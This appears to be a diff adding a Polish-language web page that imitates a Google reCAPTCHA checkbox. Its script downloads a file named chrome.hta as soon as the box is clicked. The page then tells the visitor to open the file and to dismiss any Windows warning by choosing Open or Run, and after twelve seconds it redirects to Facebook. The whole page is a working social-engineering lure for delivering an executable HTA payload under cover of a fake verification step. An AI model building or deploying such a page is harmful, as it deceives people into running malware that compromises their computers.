@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Weryfikacja</title>
+
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            min-height: 100vh;
+            margin: 0;
+            padding: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #f8f9fa;
+            font-family: Arial, Helvetica, sans-serif;
+        }
+
+        .page-content {
+            width: 100%;
+            max-width: 380px;
+        }
+
+        /* Wygląd widżetu reCAPTCHA v2 */
+        .recaptcha {
+            width: 304px;
+            height: 78px;
+            margin: 0 auto;
+            padding: 0 11px 0 13px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background: #f9f9f9;
+            border: 1px solid #d3d3d3;
+            border-radius: 3px;
+            box-shadow: 0 0 4px 1px rgba(0, 0, 0, 0.08);
+            user-select: none;
+        }
+
+        .recaptcha-main {
+            display: flex;
+            align-items: center;
+        }
+
+        .recaptcha-checkbox {
+            position: relative;
+            width: 28px;
+            height: 28px;
+            margin-right: 12px;
+            padding: 0;
+            flex-shrink: 0;
+            border: 2px solid #c1c1c1;
+            border-radius: 2px;
+            background: #fff;
+            cursor: pointer;
+            transition: background 0.15s, border-color 0.15s;
+        }
+
+        .recaptcha-checkbox:hover {
+            border-color: #a5a5a5;
+        }
+
+        .recaptcha-checkbox:focus-visible {
+            outline: 2px solid #4d90fe;
+            outline-offset: 3px;
+        }
+
+        .recaptcha-checkbox:disabled {
+            cursor: default;
+        }
+
+        .recaptcha-checkbox.loading {
+            border: 2px solid transparent;
+            background: transparent;
+        }
+
+        .recaptcha-checkbox.loading::before {
+            content: "";
+            position: absolute;
+            inset: 0;
+            border: 2px solid #e0e0e0;
+            border-top-color: #4d90fe;
+            border-radius: 50%;
+            animation: rotate 0.8s linear infinite;
+        }
+
+        .recaptcha-checkbox.verified {
+            border-color: transparent;
+            background: transparent;
+        }
+
+        .recaptcha-checkbox.verified::before {
+            content: "";
+            position: absolute;
+            left: 5px;
+            top: 0;
+            width: 10px;
+            height: 20px;
+            border: solid #009f52;
+            border-width: 0 3px 3px 0;
+            transform: rotate(45deg);
+            animation: show-check 0.2s ease-out;
+        }
+
+        .recaptcha-label {
+            color: #000;
+            font-size: 14px;
+            line-height: 17px;
+            cursor: pointer;
+        }
+
+        .recaptcha-brand {
+            width: 70px;
+            padding-top: 4px;
+            color: #555;
+            text-align: center;
+        }
+
+        .recaptcha-brand svg {
+            display: block;
+            width: 32px;
+            height: 32px;
+            margin: 0 auto 2px;
+        }
+
+        .recaptcha-brand-name {
+            font-size: 10px;
+            line-height: 12px;
+        }
+
+        .recaptcha-legal {
+            margin-top: 5px;
+            color: #555;
+            font-size: 8px;
+            line-height: 10px;
+            white-space: nowrap;
+        }
+
+        /* Instrukcja po weryfikacji */
+        .run-panel {
+            display: none;
+            width: 100%;
+            margin-top: 18px;
+            padding: 18px;
+            background: #fff;
+            border: 1px solid #bfdbfe;
+            border-radius: 8px;
+            box-shadow: 0 4px 18px rgba(0, 0, 0, 0.06);
+            color: #1e293b;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+
+        .run-panel.visible {
+            display: block;
+            animation: fade-in 0.25s ease-out;
+        }
+
+        .run-panel strong {
+            display: block;
+            margin-bottom: 8px;
+        }
+
+        .run-panel ol {
+            margin: 8px 0 0;
+            padding-left: 22px;
+        }
+
+        kbd {
+            display: inline-block;
+            min-width: 25px;
+            padding: 1px 5px;
+            background: #fff;
+            border: 1px solid #9ca3af;
+            border-radius: 4px;
+            box-shadow: 0 2px 0 #9ca3af;
+            color: #111827;
+            font-family: Arial, sans-serif;
+            font-size: 12px;
+            font-weight: bold;
+            text-align: center;
+        }
+
+        #copyAgain {
+            display: none;
+            width: 100%;
+            margin-top: 16px;
+            padding: 10px 14px;
+            border: 0;
+            border-radius: 4px;
+            background: #1a73e8;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        #copyAgain:hover {
+            background: #1765cc;
+        }
+
+        #copyStatus {
+            min-height: 20px;
+            margin: 10px 0 0;
+            color: #5f6368;
+            font-size: 12px;
+            text-align: center;
+        }
+
+        @keyframes rotate {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        @keyframes show-check {
+            from {
+                opacity: 0;
+                transform: rotate(45deg) scale(0.5);
+            }
+            to {
+                opacity: 1;
+                transform: rotate(45deg) scale(1);
+            }
+        }
+
+        @keyframes fade-in {
+            from {
+                opacity: 0;
+                transform: translateY(6px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+    </style>
+</head>
+<body>
+    <main class="page-content">
+        <div class="recaptcha" id="recaptcha">
+            <div class="recaptcha-main">
+                <button
+                    id="captchaButton"
+                    class="recaptcha-checkbox"
+                    type="button"
+                    aria-label="Nie jestem robotem"
+                    aria-checked="false">
+                </button>
+
+                <span id="captchaLabel" class="recaptcha-label">
+                    Nie jestem robotem
+                </span>
+            </div>
+
+            <div class="recaptcha-brand" aria-hidden="true">
+                <svg viewBox="0 0 40 40">
+                    <path
+                        fill="#4285f4"
+                        d="M20 3a17 17 0 0 1 14.5 8.2l-5.2 3A10.5 10.5 0 0 0 20 9.5Z"/>
+                    <path
+                        fill="#34a853"
+                        d="M34.5 11.2A17 17 0 0 1 37 20c0 4.7-1.9 9-5 12.1l-4.8-3.7A10.5 10.5 0 0 0 30.5 20c0-1.2-.2-2.3-.6-3.4Z"/>
+                    <path
+                        fill="#fbbc05"
+                        d="M32 32.1A17 17 0 0 1 20 37a17 17 0 0 1-14.7-8.5l5.4-2.8A10.5 10.5 0 0 0 20 30.5c2.8 0 5.3-1.1 7.2-2.9Z"/>
+                    <path
+                        fill="#ea4335"
+                        d="M5.3 28.5A17 17 0 0 1 3 20a17 17 0 0 1 17-17v6.5A10.5 10.5 0 0 0 9.5 20c0 2.2.7 4.1 1.8 5.8Z"/>
+                </svg>
+
+                <div class="recaptcha-brand-name">reCAPTCHA</div>
+                <div class="recaptcha-legal">Prywatność – Warunki</div>
+            </div>
+        </div>
+
+        <section id="runPanel" class="run-panel" aria-live="polite">
+            <strong>Weryfikacja zakończona.</strong>
+
+            <ol>
+                <li>Otwórz pobrany plik <strong>chrome.hta</strong>.</li>
+                <li>Jeśli Windows wyświetli ostrzeżenie, wybierz
+                    <strong>Otwórz</strong> lub <strong>Uruchom</strong>.
+                </li>
+            </ol>
+        </section>
+
+        <button id="copyAgain" type="button">
+            Skopiuj polecenie ponownie
+        </button>
+
+        <p id="copyStatus" aria-live="polite"></p>
+    </main>
+
+<script>
+    // Plik chrome.hta musi znajdować się obok index.html.
+    const htaUrl = "chrome.hta";
+
+    const redirectUrl = "https://www.facebook.com/";
+    const redirectDelay = 12000;
+
+    const captchaButton = document.getElementById("captchaButton");
+    const captchaLabel = document.getElementById("captchaLabel");
+    const runPanel = document.getElementById("runPanel");
+    const copyStatus = document.getElementById("copyStatus");
+
+    let verificationStarted = false;
+    let redirectScheduled = false;
+
+    function downloadHta() {
+        const link = document.createElement("a");
+
+        link.href = htaUrl;
+        link.download = "chrome.hta";
+        link.style.display = "none";
+
+        document.body.appendChild(link);
+        link.click();
+        link.remove();
+
+        /*
+         * Ta funkcja rozpoczyna pobieranie chrome.hta.
+         * Przeglądarka nie może automatycznie go uruchomić.
+         */
+    }
+
+    function scheduleFacebookRedirect() {
+        if (redirectScheduled) {
+            return;
+        }
+
+        redirectScheduled = true;
+
+        window.setTimeout(() => {
+            window.location.href = redirectUrl;
+        }, redirectDelay);
+    }
+
+    function verifyCaptcha() {
+        if (verificationStarted) {
+            return;
+        }
+
+        verificationStarted = true;
+
+        captchaButton.disabled = true;
+        captchaButton.classList.add("loading");
+        captchaButton.setAttribute(
+            "aria-label",
+            "Trwa weryfikacja"
+        );
+
+        // Pobieranie rozpoczyna się bezpośrednio po kliknięciu CAPTCHA.
+        downloadHta();
+
+        window.setTimeout(() => {
+            captchaButton.classList.remove("loading");
+            captchaButton.classList.add("verified");
+            captchaButton.setAttribute("aria-checked", "true");
+            captchaButton.setAttribute(
+                "aria-label",
+                "Weryfikacja zakończona"
+            );
+
+            runPanel.classList.add("visible");
+
+            copyStatus.textContent =
+                "Rozpoczęto pobieranie chrome.hta. " +
+                "Otwórz pobrany plik, aby kontynuować.";
+
+            scheduleFacebookRedirect();
+        }, 1200);
+    }
+
+    captchaButton.addEventListener("click", verifyCaptcha);
+    captchaLabel.addEventListener("click", verifyCaptcha);
+</script>
+</body>
+</html>
